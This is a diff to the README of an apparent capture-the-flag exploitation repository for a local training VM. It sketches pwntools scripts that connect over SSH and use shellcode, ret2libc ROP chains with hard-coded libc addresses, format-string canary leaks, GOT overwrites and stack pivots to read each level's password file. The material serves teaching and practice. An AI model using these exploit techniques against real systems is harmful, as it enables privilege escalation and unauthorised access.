@@ -5,16 +5,16 @@ binary owned by `flagNN`; exploiting it lets you read `/home/flagNN/.pass`, whic
 is the SSH password for the next level. 11 mandatory levels (`level00`–`level10`,
 the last a boss fight) plus 5 bonus levels (`bonus01`–`bonus05`).
 
-This README is the map. Every exploit is a single `exploit.py`, and because each
-one bundles the actual attack with a lot of identical process-driving plumbing,
-this document pulls the **clean core** of each level out of that plumbing so you
-can read the idea in a few lines, then points you at the full per-level writeup.
+This README is the map. Every exploit is a single, short `exploit.py` written with
+**pwntools**: it opens an SSH session to the VM, launches the target, sends the
+payload, and prints the flag. This document distills the **core idea** of each
+level into a few lines and points you at the full per-level writeup.
 
 - [Repository layout](#repository-layout)
 - [How to run](#how-to-run)
-- [Anatomy of an `exploit.py`](#anatomy-of-an-exploitpy) — the 3 zones every file is split into
-- [Portable libc/gadget resolution](#portable-libcgadget-resolution) — shared, explained once
-- [Shared delivery harness](#shared-delivery-harness) — shared, explained once
+- [Anatomy of an `exploit.py`](#anatomy-of-an-exploitpy) — the shape every file shares
+- [Addresses and constraints](#addresses-and-constraints) — hard-coded libc, the two payload rules
+- [Delivery pattern](#delivery-pattern) — how every level is driven (pwntools + SSH)
 - [Level-by-level core](#level-by-level-core) — the distilled exploit for each level
 - [Summary table](#summary-table)
 
@@ -31,158 +31,184 @@ rainfall/
 │   ├── level00.md            ← full writeup: protections, bug, offset, Q&A
 │   ├── flag                  ← the 32-char flag recovered for this level
 │   └── resources/
-│       ├── exploit.py        ← the exploit (CORE + shared harness, commented)
-│       └── run.sh            ← scp exploit.py to the VM and run it over SSH
+│       ├── exploit.py        ← the exploit: a short pwntools + SSH script
+│       └── run.sh            ← runs exploit.py locally (`python3 exploit.py`)
 ├── level01/ … level10/       ← same structure
 └── bonus01/ … bonus05/       ← same structure
 ```
 
-> The exploits are designed to run **on the VM**, as the `levelNN` user. The target
-> binaries live at `/home/levelNN/<name>` and are never copied into this repo
-> (the subject forbids committing binaries). `run.sh` copies `exploit.py` to the
-> VM and executes it there.
+> The exploits run **on your host** (which needs pwntools) and each one **connects
+> to the VM over SSH itself** — the `host`/`user`/`password` are set inside
+> `exploit.py`, so no password is passed in from outside. The target binaries live
+> at `/home/levelNN/<name>` on the VM and are never copied into this repo (the
+> subject forbids committing binaries). `run.sh` just runs the local `exploit.py`.
 
 ---
 
 ## How to run
 
-The VM listens for SSH on port `4242`. Find its IP from VirtualBox NAT (often
-reachable as `127.0.0.1` with a forwarded port). Passwords are supplied through
-the `SSHPASS` environment variable, never hard-coded.
+The VM listens for SSH on port `4242`, reachable as `localhost:4242` through the
+VirtualBox NAT forward. **Install pwntools on your host first** (a venv is simplest):
+
+```bash
+python3 -m venv ./venv && source venv/bin/activate && pip install pwntools
+```
+
+Each `exploit.py` already contains the SSH credentials it needs (`localhost`,
+`levelNN`, and that level's password — which is the previous level's flag), so you
+do not pass anything in.
 
 ### One level
 
 ```bash
-SSHPASS='<password for levelNN>' ./levelNN/resources/run.sh [host] [port]
+./levelNN/resources/run.sh
 ```
 
-`run.sh` reads the user (`levelNN`) from its own path, `scp`s `exploit.py` to the
-VM, runs `python3 ~/.rf_exploit.py` there, and cleans up. It prints the level's
-`.pass` (the next level's password) to stdout.
-
-> **Why `scp` and not `cat > file`?** `sshpass` injects the password through a
-> PTY; redirecting a local file into `ssh`'s stdin collides with that PTY and auth
-> fails. `scp` uses no stdin, so `sshpass` works.
+`run.sh` simply execs `python3 exploit.py` in that folder; the script SSHes to the
+VM, runs the target, and prints the level's `.pass` (the next level's flag) to
+stdout. (`run.sh` still accepts `[host] [port]` and `$SSHPASS` for compatibility
+with `run_all.sh`, but ignores them — the real values live in `exploit.py`.) You
+can equally run `python3 levelNN/resources/exploit.py` directly.
 
 ### Every level at once
 
 ```bash
-./run_all.sh [host] [port]
+./run_all.sh
 ```
 
-`run_all.sh` walks `level00 → level10 → bonus01 → bonus05`. It seeds the first
-password from `passwords.txt` (which only needs to contain `level00  level00`)
-and then **carries each recovered flag forward as the next level's password** — so
-one run chains the whole ladder. Timing-sensitive levels are retried
-(`RETRIES`, default 3) and each level is bounded by `TIMEOUT` (default 300s):
+`run_all.sh` runs `level00 → level10 → bonus01 → bonus05`. Each exploit is
+**self-sufficient and independent** — there is no password chaining, so one
+level failing no longer cascades. For each level it runs `run.sh`, greps a
+32-char flag from stdout, and **compares it against the committed `levelNN/flag`
+file** (`OK` / `MISMATCH` / `FAIL`). Flaky canary levels (a leaked canary with a
+`0x0a` byte truncates `gets`) are retried:
 
 ```bash
-RETRIES=5 TIMEOUT=600 ./run_all.sh 127.0.0.1 4242
+RETRIES=6 TIMEOUT=60 GAP=2 ./run_all.sh     # these are the defaults
 ```
 
-Dependencies on the VM: `python3`, and for the ret2libc/heap levels `nm`
-(binutils); `level08` additionally wants a `pop rdx` gadget **or** the
-`one_gadget` tool. On your host you only need `ssh`, `scp`, and `sshpass`.
+Dependencies: **pwntools on your host**. On the VM, the ret2libc levels use `nm`
+(binutils); `level04` additionally runs `gcc` there to compile its PATH helper.
+No Python is needed on the VM — the exploits run on your host.
 
 ---
 
 ## Anatomy of an `exploit.py`
 
-Every script mixes the real attack with identical boilerplate. To make the real
-attack easy to find, each file is split into labelled zones with banner comments:
+pwntools keeps each file short, so there are no section banners — every script
+reads top to bottom in the same five beats:
 
-| Banner in the file | What it is | Read it… |
-| --- | --- | --- |
-| `-- portable resolution --` | libc base, symbols, ROP gadgets, `/bin/sh` — found at runtime, no hard-coded addresses | once, [below](#portable-libcgadget-resolution) |
-| `===== CORE EXPLOIT (this level) =====` | the **only** level-specific part: offset, leak format, payload layout, ROP chain / shellcode | per level, [below](#level-by-level-core) |
-| `-- delivery harness --` | spawn the target, (leak →) send payload → drive the shell → scrape the flag | once, [below](#shared-delivery-harness) |
+1. **Header comment + constants** — one paragraph explaining the bug and the plan,
+   then the level-specific values: the offset, the hard-coded gadget/symbol
+   addresses, the UID, the payload layout.
+2. **Connect & launch** — `shell = ssh(host='localhost', user='levelNN', …)` then
+   `io = shell.process(['/home/levelNN/<bin>'], env={})`.
+3. **Leak stage** *(canary levels only)* — `recvuntil` a prompt, `sendline` a
+   format string, parse the canary out of the reply.
+4. **The core payload** — the one part that differs per level: the overflow bytes,
+   the ROP chain, or the shellcode. This is what the [level-by-level](#level-by-level-core)
+   section distills.
+5. **Drive the shell** — tell the spawned `/bin/sh` to `cat` the flag, then read
+   and print it.
 
-So to understand a level, jump to its `CORE EXPLOIT` banner. The two shared zones
-are identical in spirit everywhere and are explained once in the next two sections.
+The level-specific constants and the core payload (beats 1 and 4) are what you
+actually study per level; beats 2, 3 and 5 are the same everywhere and are
+described once in [Delivery pattern](#delivery-pattern). To read a level, open its
+(short) `exploit.py` alongside its `levelNN.md`.
 
 ---
 
-## Portable libc/gadget resolution
+## Addresses and constraints
 
-The mandatory chain runs with **ASLR off**, so a library mapped in our own process
-sits at the same base in the target. Rather than bake in addresses, the ret2libc
-and heap levels compute everything at runtime — the same exploit keeps working if
-the VM's libc is swapped:
+The whole chain runs with **ASLR off** (`/proc/sys/kernel/randomize_va_space` = 0),
+so every address is fixed from run to run. They were resolved once and are now
+**hard-coded** at the top of each file, for the VM's **glibc 2.39** at base
+`0x7ffff7c00000`:
 
 ```python
-def self_libc():                       # our libc load base == the target's (ASLR off)
-    for ln in open("/proc/self/maps"):
-        if "libc.so.6" in ln:
-            return ln.split()[-1], int(ln.split("-", 1)[0], 16)   # (path, base)
-
-LIBC, base = self_libc()
-libc = open(LIBC, "rb").read()
-
-def sym(name):                         # dynamic symbol -> absolute address
-    for ln in subprocess.check_output(["nm", "-D", LIBC]).decode().splitlines():
-        f = ln.split()
-        if len(f) >= 3 and f[-1].split("@")[0] == name:
-            return base + int(f[0], 16)
-
-def gadget(pat):                       # first 0x0a-free match of the opcode bytes
-    i = libc.find(pat)                 #   e.g. b"\x5f\xc3" = `pop rdi ; ret`
-    ...                                #   (harder levels restrict this to exec segments)
-
-SETREUID, SYSTEM = sym("setreuid"), sym("system")
-BIN_SH           = base + libc.find(b"/bin/sh\x00")
+RDI_GADGET = 0x7ffff7d0f84b   # pop rdi ; ret
+RSI_GADGET = 0x7ffff7d10b3d   # pop rsi ; ret
+SETREUID   = 0x7ffff7d27330
+SYSTEM     = 0x7ffff7c58750
+BIN_SH     = 0x7ffff7dcc42f   # "/bin/sh"
 ```
 
-The binary's own fixed addresses (GOT slots, `relay_buf`, `leave;ret`) are read
-straight from the ELF because the binaries are **not PIE**.
+The non-PIE binaries' own addresses (GOT slots, `relay_buf`, a `leave;ret` gadget)
+are read straight from the ELF — `level08` does this with pwntools:
 
-Two recurring constraints shape every payload:
+```python
+binf = ELF('/tmp/maelcum8', checksec=False)
+RELAY_BUF = binf.symbols['relay_buf']
+LEAVE_RET = next(binf.search(b'\xc9\xc3'))     # leave ; ret
+```
+
+A couple of levels resolve one thing at runtime from the VM itself rather than
+hard-coding it: **level04** looks up `execvp`'s offset with `nm -D` run over SSH
+(then adds the libc base), and **level07** picks its gadgets from an *executable*
+libc segment (a whole-file byte search would return a non-executable copy first).
+
+Two constraints shape every payload:
 
 - **`0x0a`-free.** `gets()`/`fgets()` stop at a newline, so no payload byte may be
-  `0x0a`. Gadgets and addresses are filtered to avoid it; a leaked canary that
-  contains `0x0a` just triggers a fresh run.
-- **16-byte stack alignment.** Modern libc `system()` executes a `movaps` that
-  faults unless `RSP % 16 == 0`. The chains insert 0, 1, or 2 extra `ret` gadgets
-  (`nalign` / `lead` / `inner`) and try the combinations until one lands.
+  `0x0a`. Gadgets/addresses are chosen to avoid it; if a *leaked canary* happens to
+  contain `0x0a`, `gets` truncates the payload and that single run just fails —
+  `run_all.sh` retries it.
+- **16-byte stack alignment.** `system()` runs a `movaps` that faults (a CPU #GP →
+  SIGSEGV) unless `RSP % 16 == 0`. ROP enters via `ret`, which shifts the parity, so
+  alignment is a one-bit knob: adding one `ret` gadget flips it. These frames are
+  already aligned, so the files keep **0** alignment `ret`s — the line is present
+  but commented, to add only if `system` segfaults (only `level07` needs one):
+
+  ```python
+  # rop += p64(RET_GADGET)   # alignment: add this line if system segfaults
+  ```
 
 ---
 
-## Shared delivery harness
+## Delivery pattern
 
-Each level is driven the same way through a pipe. Stripped to its essence:
+pwntools drives every level the same way: open an SSH session, launch the target
+with `shell.process`, and talk to it with `recvuntil`/`sendline`. Stripped to its
+essence (a canary level):
 
 ```python
-p = subprocess.Popen([TARGET], stdin=PIPE, stdout=PIPE, stderr=STDOUT, bufsize=0)
+import re
+from pwn import *
 
-# (canary-leak levels) stage 1 — leak in the SAME process (the canary is per-process)
-p.stdin.write(LEAK_FMT + b"\n")                 # e.g. b"%15$p"
-canary = parse_hex(read_until(b"<prompt>"))
+shell = ssh(host='localhost', user='levelNN', port=4242, password='<prev flag>')
+io = shell.process(['/home/levelNN/<bin>'], env={})   # env={} pins the stack layout
 
-# stage 2 — the overflow
-p.stdin.write(payload + b"\n")
+# stage 1 (canary levels) — leak in the SAME process; the canary is per-process
+io.recvuntil(b'<prompt>')
+io.sendline(b'%15$p')
+canary = int(re.search(rb'0x[0-9a-fA-F]+', io.recvline()).group(), 16)
 
-# stage 3 — we now have a shell running as flagNN; tell it to print the flag
-time.sleep(0.3)                                 # let /bin/sh come up first
-p.stdin.write(b"id; cat /home/flagNN/.pass; echo ===DONE===\n")
+# stage 2 — the overflow (restore the canary, then the ROP chain)
+io.recvuntil(b'<prompt>')
+io.sendline(b'A'*PAD + p64(canary) + b'B'*8 + rop)
 
-out  = read_to_eof()
-flag = re.search(rb"[a-z0-9]{32}", out)         # 32 lowercase-hex chars
+# stage 3 — a shell now runs as flagNN; tell it to print the flag
+io.sendline(b'cat /home/flagNN/.pass; exit')
+print(io.recvall(timeout=3).decode(errors='replace'))
+io.close()
 ```
 
-Why the real files look busier than this:
+The details that matter:
 
-- **Single-byte reader thread + `wait(pattern)`.** The programs print interactive
-  prompts; we must read the leak *before* sending the overflow and can't block on a
-  fixed-size read. A background thread drains stdout and `wait()` polls it for the
-  next prompt.
-- **The `time.sleep` before driving the shell.** The vulnerable `read()`/`gets()`
-  can buffer-swallow our command before `/bin/sh` is actually running, so we pause.
-- **`env={}` on the early levels.** Emptying the environment pins the stack layout,
-  so an address that was measured (level02) or scanned (level00) stays valid under
-  `run.sh`'s non-interactive SSH.
-- **`===SHELL===` / `===DONE===` markers + a 32-hex regex** make flag extraction
-  robust against banner noise.
+- **`env={}`.** Emptying the environment pins the stack layout, so a measured
+  address (`level02`) or a fixed `RET_ADDR` (`level00`) stays valid.
+- **One process for leak + overflow.** The stack canary is random **per process**,
+  so the leak and the overflow that reuses it must happen in the same
+  `shell.process` — `recvuntil` on the prompts keeps the two stages in sync.
+- **Driving the shell.** Non-interactive levels send `cat …; exit` once the shell
+  is up; a few first `sleep(0.5)` so the vulnerable `read()`/`gets()` does not
+  swallow the command before `/bin/sh` starts.
+- **`recvall` vs `recvrepeat`.** The flaky canary levels (`bonus03`, `bonus05`) end
+  with `recvrepeat(2)` + `io.close()` instead of `recvall`: a `0x0a` canary run
+  spawns no shell and keeps printing its prompt, which would make `recvall` (reads
+  until EOF) hang — `recvrepeat(2)` caps the read at 2s so a bad run fails fast.
 
-Everything below is just a different **CORE** plugged into this same harness.
+Everything below is just a different **core payload** plugged into this pattern.
 
 ---
 
@@ -196,12 +222,12 @@ in each level's own `levelNN.md`.
 ### level00 — `case` · stack overflow + shellcode ([writeup](level00/level00.md))
 
 `gets()` with no bounds check, NX off, ASLR off. Drop shellcode on the stack and
-brute-force the return address into a NOP sled.
+return into a NOP sled in front of it.
 
 ```python
-SC = b"\xeb\x15\x5f..."                       # execve("/bin/cat", "/home/flag00/.pass")
-payload = b"\x90"*88 + p64(ret) + b"\x90"*512 + SC   # pad(88) + RIP + NOP sled + SC
-# `ret` is walked downward from the stack top (/proc/self/maps) until it hits the sled.
+SC = b"\xeb\x15\x5f..."                        # execve("/bin/cat", "/home/flag00/.pass")
+RET_ADDR = 0x7fffffffef00                      # fixed stack addr in the sled (ASLR off)
+payload = b"\x90"*88 + p64(RET_ADDR) + b"\x90"*0x200 + SC   # pad(88) + RIP + sled + SC
 # cat keeps euid=flag00, so no setreuid and no shell-input needed.
 ```
 
@@ -221,7 +247,7 @@ lands at a known stack address, and return to it.
 ```python
 SC = b"..."                           # execve("/bin//sh", "-p")  (-p keeps euid=flag02)
 overflow = p64(SC_ADDR)*8 + b"\x78"   # overwrite saved rbp/ret with SC_ADDR
-subprocess.Popen([SC], executable="/home/level02/dixie", env={})   # argv[0] IS the shellcode
+io = shell.process([SC], executable="/home/level02/dixie", env={})   # argv[0] IS the shellcode
 ```
 
 ### level03 — `armitage` · ret2libc ([writeup](level03/level03.md))
@@ -236,7 +262,8 @@ payload = b"JOB:" + b"A"*(136-4) + chain      # "JOB:" satisfies validate_job; o
 
 `printf(tag)` is called twice. The first call rewrites `printf@GOT` to point at
 `execvp`; the second becomes `execvp(tag)` and runs a helper we planted on `PATH`
-whose filename *is* the tag.
+whose filename *is* the tag. `execvp`'s address is resolved at runtime (`nm -D` on
+the VM's libc + the fixed base), then the helper is compiled on the VM with `gcc`.
 
 ```python
 # overwrite the low 3 bytes of printf@GOT with &execvp, using positional writes
@@ -279,10 +306,10 @@ The vulnerable stack is a tiny `.bss` buffer, so pivot `RSP` onto the global
 call (the small stack can't host `system()`).
 
 ```python
-send(b"%p %p ...") -> canary
+send(b"%14$p ... %21$p") -> canary        # pick the canary-shaped value from the dump
 first  = b"RELAY:<len>".ljust(40,b"A") + p64(canary) + p64(relay_buf) + p64(leave_ret)
-second = p64(0) + rop     # rop = setreuid(1025) + execve("/bin/sh",0,0)   (or a one_gadget)
-# saved rbp=&relay_buf + `leave;ret` moves RSP into relay_buf
+second = p64(0) + rop     # rop = setreuid(1025) + (rbx=0; r12=0; rbp=&buf) + one_gadget
+# saved rbp=&relay_buf + `leave;ret` moves RSP into relay_buf; the one_gadget execve's /bin/sh
 ```
 
 ### level09 — `neuromancer` · canary leak + `gets` overflow ([writeup](level09/level09.md))
@@ -372,8 +399,9 @@ payload = b"A"*0x58 + p64(canary) + b"B"*8 + rop        # setreuid(1032)+system
 >
 > **ASLR is off and CET is unenforced on every one of the 16 levels** — ASLR via the
 > VM's `randomize_va_space=0`, and CET because the CPU lacks SHSTK/IBT even on the
-> binaries that advertise it. That is exactly what lets `ret`/ROP run and makes
-> `self_libc()`'s "our base == the target's base" trick valid, so neither earns a column.
+> binaries that advertise it. That is exactly what lets `ret`/ROP run and keeps every
+> address fixed from run to run, so the hard-coded libc addresses stay valid — neither
+> protection earns a column.
 >
 > **NX** is off only on level00 and level02 (executable stack → stack shellcode);
 > everywhere else it is on and defeated by code reuse / ret2libc.
